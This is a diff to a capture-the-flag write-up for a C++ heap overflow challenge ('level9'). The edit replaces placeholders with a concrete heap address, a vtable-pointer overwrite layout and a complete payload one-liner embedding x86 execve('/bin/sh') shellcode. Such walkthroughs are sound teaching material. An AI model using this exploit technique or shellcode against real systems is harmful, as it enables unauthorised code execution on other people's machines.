@@ -53,8 +53,8 @@ objdump -d level9
 Look at the main function for calls to the C++ memory allocator, operator new. In disassembly, this appears as a call to _Znwj.
 
 ```bash
-movl   $0x6c, (%esp)
-call   0x80484b0 <_Znwj@plt>
+ 8048610:	movl   $0x6c,(%esp)
+ 8048617:	call   8048530 <_Znwj@plt>
 ```
 
 ### Result
@@ -93,9 +93,14 @@ objdump -d level9
 Look for the standard indirect call sequence used for C++ virtual dispatch:
 
 ```bash
-mov    (%eax), %edx     ; Load the object's vtable pointer (vptr) into EDX
-mov    (%edx), %edx     ; Dereference the vtable to get the first function pointer
-call   *%edx            ; Jump to the function
+ 804867c:    mov    0x10(%esp),%eax
+ 8048680:    mov    (%eax),%eax
+ 8048682:    mov    (%eax),%edx
+ 8048684:    mov    0x14(%esp),%eax
+ 8048688:    mov    %eax,0x4(%esp)
+ 804868c:    mov    0x10(%esp),%eax
+ 8048690:    mov    %eax,(%esp)
+ 8048693:    call   *%edx 
 ```
 
 ### Result
@@ -103,34 +108,29 @@ This sequence confirms the exploit path. If we overwrite Object B's vptr with a 
 
 ---
 
-## Step 4 – Locating Heap Address (Dynamic Analysis)
+## Step 4 – Locate the Heap Address (Dynamic Analysis)
 
 While objdump shows us the logic, we must use GDB to find the exact memory address where our payload lands on the heap.
 
 ```bash
-gdb -q ./level9
-(gdb) break *main
-(gdb) run AAAA
+gdb ./level9 
+(gdb)break *0x804861c //Right after call of new
+(gdb)run AAAA
+(gdb)info registers eax
+(gdb)eax 0x804a008
 ```
 
-Step through the allocations using nexti until the new operator returns.
-Inspect the `EAX register` (which holds the return value of allocations):
+Result (The Offset Calculation)
+The address returned by the allocator (0x804a008) points to the very beginning of the C++ object. However, the first 4 bytes of this object are reserved for the virtual table pointer (vptr). 
 
-```bash
-(gdb) info registers
-```
+Our user-controlled input (the `annotation` buffer) begins immediately AFTER the vptr. Therefore, we must add 4 bytes to the base address to find where our payload actually starts in memory:
+0x804a008 + 4 = 0x0804a00c
 
-Inspect the memory around this address:
-```bash
-x/32wx [HEAP_ADDRESS]
-```
-
-### Result
-The user-controlled data starts at [TARGET_HEAP_ADDRESS]. This becomes our target execution address.
+This calculated address (0x0804a00c) is where our fake vtable and shellcode will reside, making it our target execution address.
 
 ---
 
-## Step 5 – Payload Construction
+## Step 5 – Understand the Payload Construction
 
 The exploit payload is constructed as follows:
 
@@ -138,22 +138,27 @@ The exploit payload is constructed as follows:
 [ Fake Function Pointer ] + [ 104 bytes Padding ] + [ Overwritten vptr ] + [ Shellcode ]
 ```
 
-1. Fake Function Pointer ([TARGET_HEAP_ADDRESS])
-Placed at the very beginning of the buffer. This acts as our fake vtable.
+*Little-Endian Formatting Note*
+Because x86 architecture is Little-Endian, memory addresses must be written into the payload in reverse byte order (Least Significant Byte first). 
+The target address `0x0804a00c` is split into bytes: 08, 04, a0, 0c.
+Reversed for the payload, it becomes: `\x0c\xa0\x04\x08`.
+
+1. Fake Function Pointer (\x0c\xa0\x04\x08)
+Placed at the very beginning of the buffer. This acts as our fake vtable, pointing back to the start of our user-controlled data.
 
 2. Padding ("A" * 104)
 Fills the remainder of Object A so we perfectly align with Object B.
 
-3. Overwritten vptr ([TARGET_HEAP_ADDRESS])
-This overwrites Object B's vptr, tricking the program into believing the vtable is located at the start of our payload.
+3. Overwritten vptr (\x0c\xa0\x04\x08)
+This overwrites Object B's vptr. When the program tries to resolve the virtual function, it reads this address, tricking the program into believing the vtable is located at `0x0804a00c` (the start of our payload).
 
-4. Shellcode
+4. Shellcode (\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80)
 Standard x86 Linux `execve("/bin/sh")` shellcode.
 
-Assambled paylode is:
+Assambled payload is:
 
 ```bash
-./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
+./level9 $(python -c 'print("\x0c\xa0\x04\x08" + "A"*104 + "\x0c\xa0\x04\x08" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80")')
 ```
 
 ---
@@ -161,7 +166,7 @@ Assambled paylode is:
 ## Step 6 - Run the Payload
 
 ```bash
-./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
+./level9 $(python -c 'print("\x0c\xa0\x04\x08" + "A"*104 + "\x0c\xa0\x04\x08" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80")')
 ```
 
 ---
@@ -183,7 +188,8 @@ The password should then be recorded for use in the next level.
 # Final Exploit Walkthrough
 
 ```bash
-./level9 $(python -c 'print("[TARGET_HEAP_ADDRESS]" + "A"*104 + "[TARGET_HEAP_ADDRESS]" + "[SHELLCODE]")')
+
+./level9 $(python -c 'print("\x0c\xa0\x04\x08" + "A"*104 + "\x0c\xa0\x04\x08" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80")')
 ```
 ---
 
@@ -193,9 +199,9 @@ Payload Field   | Value                   | Source / Discovery Method
 ----------------|-------------------------|-----------------------------------------
 Object Size     | 108 bytes               | Found via objdump -d
 Padding         | 104 bytes               | Object Size (108) minus vptr size (4)
-Heap Address    | [TARGET_HEAP_ADDRESS]   | Found dynamically via GDB heap inspection
+Heap Address    | 0x0804a00c              | Found dynamically via GDB heap inspection
 Target Overwrite| Object B's vptr         | Offset 108 bytes from start
-Shellcode       | [SHELLCODE]             | Standard x86 execve shellcode
+Shellcode       | \x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80             | Standard x86 execve shellcode
 
 ---
 
@@ -203,9 +209,9 @@ Shellcode       | [SHELLCODE]             | Standard x86 execve shellcode
 
 The hijack: The program calls the virtual function on Object B. It looks at Object B's overwritten vptr and goes to [TARGET_HEAP_ADDRESS].
 
-The fake vtable: At [TARGET_HEAP_ADDRESS], the program expects to find a function pointer. It reads the first 4 bytes and treats that as the address to jump to.
+The fake vtable: At `0x0804a00c`, the program expects to find a function pointer. It reads the first 4 bytes and treats that as the address to jump to.
 
-The jump: The program jumps to [TARGET_HEAP_ADDRESS] and begins executing instructions, eventually sliding into the shellcode.
+The jump: The program jumps to `0x0804a00c` and begins executing instructions, eventually sliding into the shellcode.
 ---
 
 # Pass
